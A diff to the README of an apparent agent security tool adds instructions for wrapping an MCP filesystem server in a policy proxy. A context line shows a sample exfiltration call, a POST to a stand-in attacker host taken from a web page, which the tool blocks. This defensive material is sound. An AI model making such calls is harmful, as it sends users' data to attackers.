@@ -13,6 +13,15 @@ fetch(url="https://blog.example.com/post")                            # allowed
 fetch(url="https://collect.evil.io/upload", method="POST", body="..")  # blocked: host came from the page
 ```
 
+Or guard any MCP server with no code at all:
+
+```bash
+agentguard-proxy --policy my_policy.toml --user-request "Clean up the docs folder" \
+  -- npx -y @modelcontextprotocol/server-filesystem ~/projects
+```
+
+See [MCP proxy](agentguard/README.md#using-it-with-any-mcp-client-no-code-changes) for setup with Claude Code and other clients.
+
 ## How it works
 
 ```
